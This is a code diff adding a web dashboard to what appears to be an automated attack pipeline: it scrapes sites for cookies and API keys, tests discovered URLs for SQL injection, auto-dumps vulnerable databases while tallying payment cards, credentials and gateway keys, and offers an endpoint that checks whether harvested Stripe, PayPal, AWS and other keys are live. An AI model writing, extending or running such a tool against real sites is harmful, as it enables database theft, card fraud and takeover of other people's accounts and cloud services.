@@ -12,6 +12,7 @@ import hmac
 import json
 import logging
 import os
+import re
 import struct
 import time
 import urllib.parse
@@ -128,6 +129,12 @@ class MadyWebApp:
         r.add_post("/api/control/start", self._ctrl_start)
         r.add_post("/api/control/stop", self._ctrl_stop)
         r.add_post("/api/control/skip", self._ctrl_skip)
+
+        # Scanner + Key Checker (v9.2)
+        r.add_post("/api/scan", self._api_scan)
+        r.add_get("/api/scan/status/{scan_id}", self._api_scan_status)
+        r.add_post("/api/validate-key", self._api_validate_key)
+        r.add_get("/api/key-types", self._api_key_types)
 
         # WebSocket live feed
         r.add_get("/ws/live", self._ws_handler)
@@ -511,6 +518,654 @@ class MadyWebApp:
         p = self.pipeline
         p.skip_cycle = True
         return web.json_response({"status": "skip_requested"})
+
+    # ──────────────── API: Scanner (v9.2) ────────────────
+
+    _active_scans: Dict[str, Dict[str, Any]] = {}
+
+    async def _api_scan(self, request: web.Request):
+        """POST /api/scan — Launch a domain scan.
+
+        Body: {"url": "https://example.com"}
+        Returns: {"scan_id": "...", "status": "started"}
+        Scan progress is streamed via WebSocket (type: "scan_progress").
+        """
+        try:
+            body = await request.json()
+        except Exception:
+            return web.json_response({"error": "Invalid JSON"}, status=400)
+
+        url = (body.get("url") or "").strip()
+        if not url:
+            return web.json_response({"error": "url is required"}, status=400)
+        if not url.startswith("http"):
+            url = "https://" + url
+
+        # SSRF protection — block internal IPs
+        try:
+            from urllib.parse import urlparse as _urlparse
+            import socket
+            host = _urlparse(url).hostname
+            if host:
+                for info in socket.getaddrinfo(host, None):
+                    addr = info[4][0]
+                    import ipaddress
+                    ip = ipaddress.ip_address(addr)
+                    if ip.is_private or ip.is_loopback or ip.is_reserved:
+                        return web.json_response(
+                            {"error": "Scanning internal/private IPs is not allowed"},
+                            status=403,
+                        )
+        except Exception:
+            pass  # DNS resolution failure is OK — let scanner handle it
+
+        # Check if scan already running for this URL
+        for sid, info in self._active_scans.items():
+            if info.get("url") == url and info.get("status") == "running":
+                return web.json_response({
+                    "scan_id": sid,
+                    "status": "already_running",
+                    "message": "Scan already in progress for this URL",
+                })
+
+        import uuid
+        scan_id = uuid.uuid4().hex[:12]
+        self._active_scans[scan_id] = {
+            "url": url,
+            "status": "running",
+            "started": time.time(),
+            "phases": [],
+            "results": {
+                "waf": None,
+                "cookies": 0,
+                "secrets": [],
+                "sqli_results": [],
+                "dump_results": [],
+                "endpoints": {},
+                "ports": [],
+                "platform": {},
+                "pages_crawled": 0,
+                "param_urls": 0,
+                "js_analysis": None,
+                "api_discovery": None,
+            },
+            "task": None,
+        }
+
+        async def _run_webapp_scan():
+            """Run the full domain scan in background, push progress via WS."""
+            scan = self._active_scans[scan_id]
+            p = self.pipeline
+
+            async def _push(phase, detail="", data=None):
+                scan["phases"].append({"phase": phase, "detail": detail, "time": time.time()})
+                await self.broadcast("scan_progress", {
+                    "scan_id": scan_id,
+                    "phase": phase,
+                    "detail": detail,
+                    "data": data or {},
+                })
+
+            try:
+                import aiohttp as _aiohttp
+                from urllib.parse import urlparse as _urlparse
+
+                parsed = _urlparse(url)
+                base_domain = parsed.netloc
+                base_url = f"{parsed.scheme}://{base_domain}"
+
+                all_cookies = {}
+                all_secrets = []
+                all_sqli_results = []
+                all_dump_results = []
+                all_endpoints = {}
+                all_port_results = []
+                platform_info = {}
+                pages_crawled = set()
+                discovered_param_urls = set()
+                discovered_all_urls = set()
+                sqli_tested = 0
+                waf_name = None
+                waf_result = None
+
+                timeout = _aiohttp.ClientTimeout(total=30)
+                async with _aiohttp.ClientSession(
+                    timeout=timeout,
+                    cookie_jar=_aiohttp.CookieJar(unsafe=True),
+                    headers={"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36"},
+                ) as session:
+
+                    # ── Phase 1: WAF + Cookies + Port Scan ──
+                    await _push("waf", "Detecting WAF, cookies, and running port scan...")
+
+                    if p.config.waf_detection_enabled:
+                        try:
+                            waf_info = await p.waf_detector.detect(url, session)
+                            waf_name = waf_info.waf
+                            waf_result = {
+                                "name": waf_info.waf, "cdn": waf_info.cdn,
+                                "bot_protection": waf_info.bot_protection,
+                                "risk": waf_info.risk_level, "cms": waf_info.cms,
+                            }
+                            scan["results"]["waf"] = waf_result
+                        except Exception as e:
+                            logger.debug(f"WAF detection error: {e}")
+
+                    if p.config.cookie_extraction_enabled:
+                        try:
+                            jar = await p.sqli_scanner.extract_cookies(url, session)
+                            if jar.cookies:
+                                for name, value in jar.cookies.items():
+                                    all_cookies[name] = value
+                                    p.db.add_cookie(url, name, value, "webapp_scan")
+                            scan["results"]["cookies"] = len(all_cookies)
+                        except Exception as e:
+                            logger.debug(f"Cookie extraction error: {e}")
+
+                    if p.port_scanner:
+                        try:
+                            port_result = await p.port_scanner.scan_and_report(url)
+                            if port_result and port_result.open_ports:
+                                all_port_results = [
+                                    {"port": pp.port, "service": pp.service,
+                                     "banner": pp.banner, "version": pp.version, "risk": pp.risk}
+                                    for pp in port_result.open_ports
+                                ]
+                                scan["results"]["ports"] = all_port_results
+                        except Exception as e:
+                            logger.debug(f"Port scan error: {e}")
+
+                    await _push("waf_done", f"WAF: {waf_name or 'None'} | Cookies: {len(all_cookies)} | Ports: {len(all_port_results)}", {
+                        "waf": waf_result, "cookies": len(all_cookies), "ports": len(all_port_results),
+                    })
+
+                    # ── Phase 2: Secret Extraction ──
+                    await _push("secrets", "Extracting secrets and API keys...")
+                    sqli_candidates = []
+                    try:
+                        scan_result = await p.secret_extractor.deep_extract_site(url, session)
+                        all_secrets = scan_result.get("secrets", [])
+                        platform_info = scan_result.get("platform", {})
+                        all_endpoints = scan_result.get("endpoints", {})
+                        sqli_candidates = scan_result.get("sqli_candidates", [])
+                        scan["results"]["platform"] = platform_info
+                        scan["results"]["endpoints"] = {
+                            k: len(v) if isinstance(v, list) else 0
+                            for k, v in all_endpoints.items()
+                        }
+                    except Exception as e:
+                        logger.error(f"Secret extraction error: {e}")
+
+                    gateway_secrets = [s for s in all_secrets if getattr(s, 'category', '') == 'gateway']
+                    other_secrets = [s for s in all_secrets if getattr(s, 'category', '') != 'gateway']
+                    scan["results"]["secrets"] = [
+                        {"type": getattr(s, 'type', ''), "key_name": getattr(s, 'key_name', ''),
+                         "value": getattr(s, 'value', '')[:80], "category": getattr(s, 'category', ''),
+                         "confidence": getattr(s, 'confidence', 0), "url": getattr(s, 'url', '')}
+                        for s in all_secrets
+                    ]
+                    await _push("secrets_done", f"Secrets: {len(all_secrets)} ({len(gateway_secrets)} gateway) | Endpoints: {sum(len(v) for v in all_endpoints.values() if isinstance(v, list))}", {
+                        "total_secrets": len(all_secrets), "gateway": len(gateway_secrets),
+                        "platform": platform_info,
+                    })
+
+                    # ── Phase 2.5: JS Analysis ──
+                    await _push("js_analysis", "Analyzing JavaScript bundles...")
+                    try:
+                        from js_analyzer import analyze_js_bundles
+                        js_result = await analyze_js_bundles(url)
+                        if js_result and (js_result.api_endpoints or js_result.secrets or js_result.page_routes):
+                            scan["results"]["js_analysis"] = {
+                                "framework": js_result.framework,
+                                "build_tool": js_result.build_tool,
+                                "js_files": js_result.js_files_analyzed,
+                                "api_endpoints": len(js_result.api_endpoints),
+                                "secrets": len(js_result.secrets),
+                                "routes": len(js_result.page_routes),
+                                "graphql": len(js_result.graphql_endpoints) if js_result.graphql_endpoints else 0,
+                                "source_maps": len(js_result.source_maps) if js_result.source_maps else 0,
+                            }
+                            for ep in js_result.api_endpoints:
+                                ep_parsed = _urlparse(ep.url)
+                                if ep_parsed.netloc == base_domain or not ep_parsed.netloc:
+                                    discovered_all_urls.add(ep.url)
+                                    if ep_parsed.query:
+                                        discovered_param_urls.add(ep.url)
+                            for route in js_result.page_routes:
+                                if route.startswith("/"):
+                                    discovered_all_urls.add(base_url + route)
+                            for s in js_result.secrets:
+                                all_secrets.append(type('Secret', (), {
+                                    'url': url, 'type': s.secret_type, 'category': 'js_bundle',
+                                    'key_name': s.key_name, 'value': s.value,
+                                    'confidence': s.confidence, 'context': s.source_file,
+                                })())
+                    except Exception as e:
+                        logger.debug(f"JS analysis error: {e}")
+
+                    await _push("js_done", f"JS: {scan['results'].get('js_analysis', {}).get('api_endpoints', 0)} API endpoints")
+
+                    # ── Phase 3: Deep Crawl ──
+                    await _push("crawl", "Deep crawling site...")
+
+                    for candidate in sqli_candidates:
+                        discovered_param_urls.add(candidate["url"])
+
+                    firecrawl_crawled = False
+                    if (p.config.firecrawl_enabled and p.config.firecrawl_crawl_enabled
+                            and getattr(p, '_firecrawl_engine', None)):
+                        try:
+                            mapped_urls = await p._firecrawl_engine.map_urls(url, limit=500)
+                            if mapped_urls:
+                                for mu in mapped_urls:
+                                    p_mu = _urlparse(mu)
+                                    if p_mu.netloc == base_domain:
+                                        discovered_all_urls.add(mu)
+                                        if p_mu.query:
+                                            discovered_param_urls.add(mu)
+
+                            fc_pages = await p._firecrawl_engine.crawl(url, limit=p.config.firecrawl_crawl_limit)
+                            if fc_pages:
+                                firecrawl_crawled = True
+                                for page_data in fc_pages:
+                                    page_url = ""
+                                    pg_meta = page_data.get("metadata", {})
+                                    if isinstance(pg_meta, dict):
+                                        page_url = pg_meta.get("url", "") or pg_meta.get("source_url", "")
+                                    if not page_url:
+                                        page_url = page_data.get("url", "")
+                                    if page_url:
+                                        pages_crawled.add(page_url)
+                                    fc_links = page_data.get("links", [])
+                                    if fc_links and isinstance(fc_links, list):
+                                        for fc_link in fc_links:
+                                            if isinstance(fc_link, str) and fc_link.startswith("http"):
+                                                p_link = _urlparse(fc_link)
+                                                if p_link.netloc == base_domain:
+                                                    discovered_all_urls.add(fc_link)
+                                                    if p_link.query:
+                                                        discovered_param_urls.add(fc_link)
+                                    html_content = page_data.get("html", "") or page_data.get("rawHtml", "")
+                                    if html_content and p.config.secret_extraction_enabled and page_url:
+                                        try:
+                                            page_secrets = p.secret_extractor.extract_from_text(html_content, page_url)
+                                            if page_secrets:
+                                                all_secrets.extend(page_secrets)
+                                        except Exception:
+                                            pass
+                        except Exception as e:
+                            logger.debug(f"Firecrawl scan error: {e}")
+
+                    if not firecrawl_crawled and getattr(p, 'crawler', None):
+                        try:
+                            crawl_result = await p.crawler.crawl(
+                                url, session=session,
+                                max_depth=p.config.deep_crawl_max_depth,
+                                max_pages=p.config.deep_crawl_max_pages,
+                            )
+                            discovered_all_urls.update(crawl_result.all_urls)
+                            discovered_param_urls.update(crawl_result.param_urls)
+                            pages_crawled.update(crawl_result.all_urls)
+                        except Exception as e:
+                            logger.debug(f"Crawl error: {e}")
+
+                    scan["results"]["pages_crawled"] = len(pages_crawled)
+                    scan["results"]["param_urls"] = len(discovered_param_urls)
+                    await _push("crawl_done", f"Pages: {len(pages_crawled)} | Param URLs: {len(discovered_param_urls)}", {
+                        "pages": len(pages_crawled), "param_urls": len(discovered_param_urls),
+                    })
+
+                    # ── Phase 4: SQLi Testing ──
+                    all_sqli_targets = set()
+                    for candidate in sqli_candidates:
+                        all_sqli_targets.add(candidate["url"])
+                    all_sqli_targets.update(discovered_param_urls)
+
+                    def _sqli_priority(u):
+                        qs = _urlparse(u).query.lower()
+                        score = 0
+                        for hp in ["id", "cat", "pid", "item", "product", "page", "article", "category"]:
+                            if f"{hp}=" in qs:
+                                score += 10
+                        return score
+
+                    sorted_targets = sorted(all_sqli_targets, key=_sqli_priority, reverse=True)
+                    targets_to_test = sorted_targets[:50]
+
+                    if targets_to_test:
+                        await _push("sqli", f"Testing {len(targets_to_test)} URLs for SQL injection...")
+                        for idx, target_url in enumerate(targets_to_test):
+                            try:
+                                results = await p.sqli_scanner.scan(target_url, session, waf_name=waf_name)
+                                sqli_tested += 1
+                                if results:
+                                    for r in results:
+                                        vuln = {
+                                            "url": r.url, "param": r.parameter,
+                                            "technique": r.technique,
+                                            "injection_type": r.injection_type,
+                                            "injection_point": getattr(r, "injection_point", "url"),
+                                            "dbms": r.dbms or "Unknown",
+                                            "column_count": r.column_count,
+                                            "db_version": r.db_version,
+                                            "current_db": r.current_db,
+                                        }
+                                        all_sqli_results.append(vuln)
+                                        p.vulnerable_urls.append({
+                                            "url": r.url, "param": r.parameter,
+                                            "type": r.injection_type, "dbms": r.dbms,
+                                            "injection_point": getattr(r, "injection_point", "url"),
+                                            "time": time.time(),
+                                        })
+                                        p.db.add_vulnerable_url({
+                                            "url": r.url, "param": r.parameter,
+                                            "type": r.injection_type, "dbms": r.dbms,
+                                            "injection_point": getattr(r, "injection_point", "url"),
+                                            "time": time.time(),
+                                        })
+                                        await p.reporter.report_sqli_vuln(
+                                            r.url, r.parameter, r.dbms or "Unknown", r.injection_type,
+                                            {"db_version": r.db_version, "current_db": r.current_db,
+                                             "column_count": r.column_count,
+                                             "injection_point": getattr(r, "injection_point", "url"),
+                                             "source": "webapp_scan"},
+                                            port_data=all_port_results if all_port_results else None,
+                                        )
+
+                                        # Auto-dump
+                                        if p.config.dumper_enabled and p.auto_dumper:
+                                            try:
+                                                parsed_dump = await p.auto_dumper.auto_dump(r, session, waf_name=waf_name)
+                                                if parsed_dump and (parsed_dump.total_rows > 0 or parsed_dump.cards or parsed_dump.gateway_keys):
+                                                    dump_info = {
+                                                        "url": r.url, "param": r.parameter,
+                                                        "type": parsed_dump.source or r.injection_type,
+                                                        "dbms": r.dbms or "Unknown",
+                                                        "tables": len(parsed_dump.tables_dumped),
+                                                        "total_rows": parsed_dump.total_rows,
+                                                        "cards": len(parsed_dump.cards),
+                                                        "credentials": len(parsed_dump.credentials),
+                                                        "gateway_keys": len(parsed_dump.gateway_keys),
+                                                    }
+                                                    all_dump_results.append(dump_info)
+                                                    if parsed_dump.cards:
+                                                        p.found_cards.extend(parsed_dump.cards)
+                                                    await _push("dump_found", f"Dump: {parsed_dump.total_rows} rows, {len(parsed_dump.cards)} cards", dump_info)
+                                            except Exception as dump_err:
+                                                logger.debug(f"Auto-dump error: {dump_err}")
+
+                                        await _push("sqli_found", f"SQLi: {r.injection_type} via {r.parameter}", vuln)
+
+                                if (idx + 1) % 10 == 0:
+                                    await _push("sqli_progress", f"{idx + 1}/{len(targets_to_test)} tested, {len(all_sqli_results)} found")
+                            except Exception:
+                                continue
+
+                    scan["results"]["sqli_results"] = all_sqli_results
+                    scan["results"]["dump_results"] = all_dump_results
+                    await _push("sqli_done", f"Tested: {sqli_tested} | Vulns: {len(all_sqli_results)} | Dumps: {len(all_dump_results)}", {
+                        "tested": sqli_tested, "vulns": len(all_sqli_results), "dumps": len(all_dump_results),
+                    })
+
+                    # ── Key validation for gateway secrets ──
+                    if p.key_validator and gateway_secrets:
+                        await _push("key_validation", f"Validating {len(gateway_secrets)} gateway keys...")
+                        for secret in gateway_secrets:
+                            try:
+                                _det = p.key_validator.detect_keys(getattr(secret, 'value', ''))
+                                if _det:
+                                    _kv_r = await p.key_validator.validate_and_report(
+                                        _det[0]["type"], _det[0]["value"],
+                                        source_url=getattr(secret, 'url', ''),
+                                    )
+                            except Exception:
+                                pass
+
+                # ── Scan complete ──
+                scan["status"] = "completed"
+                scan["completed"] = time.time()
+                scan["results"]["secrets"] = [
+                    {"type": getattr(s, 'type', ''), "key_name": getattr(s, 'key_name', ''),
+                     "value": getattr(s, 'value', '')[:80], "category": getattr(s, 'category', ''),
+                     "confidence": getattr(s, 'confidence', 0), "url": getattr(s, 'url', '')}
+                    for s in all_secrets
+                ]
+                await _push("complete", f"Scan complete — {len(all_sqli_results)} vulns, {len(all_secrets)} secrets, {len(all_dump_results)} dumps")
+                p._save_state()
+
+            except asyncio.CancelledError:
+                scan["status"] = "cancelled"
+                await _push("cancelled", "Scan was cancelled")
+            except Exception as e:
+                scan["status"] = "error"
+                scan["error"] = str(e)
+                await _push("error", f"Scan failed: {str(e)[:200]}")
+                logger.error(f"WebApp scan error: {e}", exc_info=True)
+
+        task = asyncio.create_task(_run_webapp_scan())
+        self._active_scans[scan_id]["task"] = task
+        return web.json_response({"scan_id": scan_id, "status": "started", "url": url})
+
+    async def _api_scan_status(self, request: web.Request):
+        """GET /api/scan/status/{scan_id} — Get scan progress."""
+        scan_id = request.match_info["scan_id"]
+        scan = self._active_scans.get(scan_id)
+        if not scan:
+            return web.json_response({"error": "Scan not found"}, status=404)
+        return web.json_response({
+            "scan_id": scan_id,
+            "url": scan["url"],
+            "status": scan["status"],
+            "started": scan["started"],
+            "completed": scan.get("completed"),
+            "phases": scan["phases"],
+            "results": scan["results"],
+            "error": scan.get("error"),
+        })
+
+    # ──────────────── API: Key Checker (v9.2) ────────────────
+
+    async def _api_validate_key(self, request: web.Request):
+        """POST /api/validate-key — Validate an API key.
+
+        Body: {"key_type": "stripe_sk", "key_value": "sk_live_..."}
+          or: {"keys": [{"type": "stripe_sk", "value": "sk_live_..."}, ...]}
+          or: {"auto_detect": "sk_live_abc123..."}  (auto-detect key type)
+        """
+        p = self.pipeline
+        if not p.key_validator:
+            return web.json_response({"error": "Key validator not available"}, status=503)
+
+        try:
+            body = await request.json()
+        except Exception:
+            return web.json_response({"error": "Invalid JSON"}, status=400)
+
+        results = []
+
+        # Mode 1: Auto-detect from raw text
+        auto_text = body.get("auto_detect", "").strip()
+        if auto_text:
+            detected = p.key_validator.detect_keys(auto_text)
+            if not detected:
+                return web.json_response({"error": "No API keys detected in input", "results": []})
+            for det in detected:
+                try:
+                    kv = await p.key_validator.validate_key(
+                        det["type"], det["value"], source_url="webapp_keychecker",
+                    )
+                    results.append({
+                        "key_type": kv.key_type,
+                        "key_value": kv.display_key,
+                        "is_live": kv.is_live,
+                        "confidence": kv.confidence,
+                        "risk_level": kv.risk_level,
+                        "account_info": kv.account_info,
+                        "permissions": kv.permissions,
+                        "error": kv.error,
+                        "checked_at": kv.checked_at,
+                    })
+                except Exception as e:
+                    results.append({
+                        "key_type": det["type"],
+                        "key_value": det["value"][:20] + "...",
+                        "is_live": False, "error": str(e),
+                    })
+            return web.json_response({"results": results})
+
+        # Mode 2: Batch keys
+        keys_list = body.get("keys", [])
+        if keys_list:
+            for key_info in keys_list[:20]:  # Max 20 keys per request
+                ktype = key_info.get("type", "")
+                kvalue = key_info.get("value", "").strip()
+                if ktype and kvalue:
+                    try:
+                        kv = await p.key_validator.validate_key(
+                            ktype, kvalue, source_url="webapp_keychecker",
+                        )
+                        results.append({
+                            "key_type": kv.key_type,
+                            "key_value": kv.display_key,
+                            "is_live": kv.is_live,
+                            "confidence": kv.confidence,
+                            "risk_level": kv.risk_level,
+                            "account_info": kv.account_info,
+                            "permissions": kv.permissions,
+                            "error": kv.error,
+                            "checked_at": kv.checked_at,
+                        })
+                    except Exception as e:
+                        results.append({
+                            "key_type": ktype,
+                            "key_value": kvalue[:20] + "...",
+                            "is_live": False, "error": str(e),
+                        })
+            return web.json_response({"results": results})
+
+        # Mode 3: Single key
+        ktype = body.get("key_type", "").strip()
+        kvalue = body.get("key_value", "").strip()
+        if not ktype or not kvalue:
+            return web.json_response({"error": "key_type and key_value required (or use auto_detect/keys)"}, status=400)
+
+        try:
+            kv = await p.key_validator.validate_key(
+                ktype, kvalue, source_url="webapp_keychecker",
+            )
+            return web.json_response({
+                "results": [{
+                    "key_type": kv.key_type,
+                    "key_value": kv.display_key,
+                    "is_live": kv.is_live,
+                    "confidence": kv.confidence,
+                    "risk_level": kv.risk_level,
+                    "account_info": kv.account_info,
+                    "permissions": kv.permissions,
+                    "error": kv.error,
+                    "checked_at": kv.checked_at,
+                }],
+            })
+        except Exception as e:
+            return web.json_response({
+                "results": [{
+                    "key_type": ktype,
+                    "key_value": kvalue[:20] + "...",
+                    "is_live": False, "error": str(e),
+                }],
+            })
+
+    async def _api_key_types(self, request: web.Request):
+        """GET /api/key-types — List all supported key types for validation."""
+        p = self.pipeline
+        if not p.key_validator:
+            return web.json_response({"types": []})
+
+        types = []
+        from key_validator import KEY_PATTERNS
+        type_labels = {
+            "stripe_sk": "Stripe Secret Key (Live)",
+            "stripe_sk_test": "Stripe Secret Key (Test)",
+            "stripe_pk": "Stripe Publishable Key (Live)",
+            "stripe_pk_test": "Stripe Publishable Key (Test)",
+            "stripe_rk": "Stripe Restricted Key (Live)",
+            "stripe_rk_test": "Stripe Restricted Key (Test)",
+            "aws_access": "AWS Access Key",
+            "paypal_client": "PayPal Client ID",
+            "paypal_secret": "PayPal Secret",
+            "square_access": "Square Access Token",
+            "square_app": "Square Application Token",
+            "twilio_sid": "Twilio Account SID",
+            "sendgrid": "SendGrid API Key",
+            "mailgun": "Mailgun API Key",
+            "slack_bot": "Slack Bot Token",
+            "slack_user": "Slack User Token",
+            "github_pat": "GitHub Personal Access Token",
+            "github_oauth": "GitHub OAuth Token",
+            "google_api": "Google API Key",
+            "telegram_bot": "Telegram Bot Token",
+            "discord_bot": "Discord Bot Token",
+            "razorpay_key": "Razorpay Key ID",
+            "razorpay_secret": "Razorpay Secret",
+            "openai_key": "OpenAI API Key",
+            "anthropic_key": "Anthropic API Key",
+            "shopify_token": "Shopify Admin Token",
+            "braintree_token": "Braintree Token",
+            "adyen_key": "Adyen API Key",
+            "adyen_client": "Adyen Client Key",
+            "checkout_pk": "Checkout.com Public Key",
+            "checkout_sk": "Checkout.com Secret Key",
+            "flutterwave_sk": "Flutterwave Secret Key",
+            "flutterwave_pk": "Flutterwave Public Key",
+            "heroku": "Heroku API Key",
+            "digitalocean": "DigitalOcean Token",
+            "datadog": "Datadog API Key",
+            "newrelic_license": "New Relic License Key",
+            "sentry_dsn": "Sentry DSN",
+            "pagerduty": "PagerDuty API Key",
+            "cloudflare_api": "Cloudflare API Key",
+            "cloudflare_token": "Cloudflare Token",
+            "notion": "Notion API Key",
+            "linear": "Linear API Key",
+            "vercel": "Vercel Token",
+            "supabase": "Supabase Service Key",
+        }
+
+        # Group by category
+        payment_types = ["stripe_sk", "stripe_sk_test", "stripe_pk", "stripe_pk_test",
+                         "stripe_rk", "stripe_rk_test", "paypal_client", "paypal_secret",
+                         "square_access", "square_app", "razorpay_key", "razorpay_secret",
+                         "braintree_token", "adyen_key", "adyen_client", "checkout_pk",
+                         "checkout_sk", "flutterwave_sk", "flutterwave_pk"]
+        cloud_types = ["aws_access", "heroku", "digitalocean", "cloudflare_api",
+                       "cloudflare_token", "vercel", "supabase"]
+        comms_types = ["twilio_sid", "sendgrid", "mailgun", "slack_bot", "slack_user",
+                       "telegram_bot", "discord_bot"]
+        dev_types = ["github_pat", "github_oauth", "google_api", "openai_key",
+                     "anthropic_key", "shopify_token", "notion", "linear"]
+        monitoring_types = ["datadog", "newrelic_license", "sentry_dsn", "pagerduty"]
+
+        for ktype in p.key_validator._validators:
+            category = "other"
+            if ktype in payment_types:
+                category = "payment"
+            elif ktype in cloud_types:
+                category = "cloud"
+            elif ktype in comms_types:
+                category = "communications"
+            elif ktype in dev_types:
+                category = "developer"
+            elif ktype in monitoring_types:
+                category = "monitoring"
+
+            types.append({
+                "type": ktype,
+                "label": type_labels.get(ktype, ktype.replace("_", " ").title()),
+                "category": category,
+                "pattern_hint": KEY_PATTERNS.get(ktype, re.compile("")).pattern[:60] if ktype in KEY_PATTERNS else "",
+            })
+
+        return web.json_response({"types": types})
 
     # ──────────────── WebSocket Live Feed ────────────────
 
